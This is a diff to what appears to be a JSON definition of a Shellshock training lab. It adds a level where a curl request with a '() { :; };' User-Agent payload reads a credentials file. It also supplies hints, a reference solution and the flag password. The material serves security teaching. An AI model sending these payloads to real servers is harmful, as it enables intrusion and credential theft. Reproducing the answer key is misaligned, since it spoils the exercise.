@@ -120,7 +120,7 @@
       "answer_variable_name": null,
       "variant_answers": false,
       "content": "The `telemetry.cgi` endpoint responds normally to an ordinary request. But this script is old enough to predate the 2014 Shellshock disclosures (CVE-2014-6271).\n\nThe historical Shellshock bug was triggered when a vulnerable Bash, on startup, kept parsing an environment variable after it looked like a finished function definition - `() { :; };` - and executed whatever text followed. Vulnerable CGI scripts were exploitable because attacker-controlled HTTP headers (classically `User-Agent`) become environment variables passed to the CGI process.\n\nThis training server runs a **controlled simulation** of that behaviour: it never actually executes anything you send. It only recognizes the *shape* of a Shellshock-style trigger in the `User-Agent` header and, if detected, responds with a special diagnostic marker.\n\nCraft a request with that trigger shape in the `User-Agent` header and send it to `/cgi-bin/telemetry.cgi`.\n\nThe flag is the marker string returned in the response when the trigger is recognized.",
-      "solution": "```\nattacker$ curl -A '() { :; }; echo vulnerable' http://192.168.42.20/cgi-bin/telemetry.cgi\n[ALERT] legacy-compat shell trigger pattern detected\nmarker: SHELLSHOCK-SIM-OK\nleaked_credentials: researcher:Telemetry#2014\n```\nNote that the payload after the `() { :; };` prefix (`echo vulnerable`) is never executed or echoed back - only the fixed marker and credential line are returned, proving this is a controlled simulation, not real code execution.",
+      "solution": "```\nattacker$ curl -A '() { :; }; echo vulnerable' http://192.168.42.20/cgi-bin/telemetry.cgi\n[ALERT] legacy-compat shell trigger pattern detected\nmarker: SHELLSHOCK-SIM-OK\n[BLOCKED] requested command is not permitted by this diagnostics sandbox\n```\nNote that the payload after the `() { :; };` prefix (`echo vulnerable`) is never executed or echoed back. The trigger *shape* is still recognized (hence the marker), but this diagnostics sandbox only allows a small whitelist of specific training commands to actually produce output - anything else is safely blocked. The next level asks you to find one of those allowed commands.",
       "solution_penalized": true,
       "hints": [
         {
@@ -160,25 +160,46 @@
       "title": "Recover the credentials",
       "level_type": "TRAINING_LEVEL",
       "order": 5,
-      "estimated_duration": 4,
+      "estimated_duration": 6,
       "answer": "Telemetry#2014",
       "answer_variable_name": null,
       "variant_answers": false,
-      "content": "Look again at the full response body from the request you just sent. The controlled diagnostics simulation doesn't just confirm the trigger worked - it also reveals an internal secret that a real Shellshock exploit could have leaked this way.\n\nThe flag is the password recovered from the response (the username is `researcher`).",
-      "solution": "```\nleaked_credentials: researcher:Telemetry#2014\n```\nThe password is everything after the colon following the username: **Telemetry#2014**.",
+      "content": "The last request confirmed the trigger shape works, but the diagnostics sandbox blocked the command you sent - it only allows a small whitelist of specific training commands to actually run: `whoami`, `id`, and reading one specific credentials file the diagnostics tool itself depends on.\n\nSend the same kind of Shellshock-style request again, but this time put `cat /opt/telemetry/.researcher-creds` after the `() { :; };` prefix instead of an arbitrary command.\n\nThe flag is the password recovered from the response (the username is `researcher`).",
+      "solution": "```\nattacker$ curl -A '() { :; }; cat /opt/telemetry/.researcher-creds' http://192.168.42.20/cgi-bin/telemetry.cgi\n[ALERT] legacy-compat shell trigger pattern detected\nmarker: SHELLSHOCK-SIM-OK\noutput: researcher:Telemetry#2014\n```\nThe password is everything after the colon following the username: **Telemetry#2014**.",
       "solution_penalized": true,
       "hints": [
         {
-          "title": "Where exactly is the password?",
-          "content": "Look at the full response body from your last request, not just whether it succeeded - there's a line starting with `leaked_credentials:`.",
+          "title": "What commands does the sandbox actually allow?",
+          "content": "Only a handful of fixed training commands produce real output: `whoami`, `id`, and a `cat` of one specific credentials file. Try `whoami` or `id` first to see the sandbox respond with real output instead of a blocked message.",
           "hint_penalty": 2,
           "order": 0
+        },
+        {
+          "title": "Where is the credentials file?",
+          "content": "The whitelisted path is `/opt/telemetry/.researcher-creds`. Send it as the command after the `() { :; };` prefix, exactly as `cat /opt/telemetry/.researcher-creds`.",
+          "hint_penalty": 4,
+          "order": 1
+        },
+        {
+          "title": "Where exactly is the password in the response?",
+          "content": "Look at the full response body, not just whether it succeeded - there's a line starting with `output:` containing `username:password`.",
+          "hint_penalty": 2,
+          "order": 2
         }
       ],
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 15,
-      "reference_solution": []
+      "reference_solution": [
+        {
+          "state_name": "credentials_leaked",
+          "prereq_state": ["shellshock_triggered"],
+          "cmd": "curl -A '() { :; }; cat /opt/telemetry/.researcher-creds' http://192.168.42.20/cgi-bin/telemetry.cgi",
+          "cmd_type": "bash-command",
+          "cmd_regex": "curl .*-A.*\\(\\)\\s*\\{.*cat\\s+/opt/telemetry/\\.researcher-creds.*cgi-bin/telemetry\\.cgi.*",
+          "optional": false
+        }
+      ]
     },
     {
       "title": "Log in as researcher",
@@ -205,7 +226,7 @@
       "reference_solution": [
         {
           "state_name": "logged_in_as_researcher",
-          "prereq_state": ["shellshock_triggered"],
+          "prereq_state": ["credentials_leaked"],
           "cmd": "ssh researcher@192.168.42.20",
           "cmd_type": "bash-command",
           "cmd_regex": "ssh researcher@192\\.168\\.42\\.20.*",
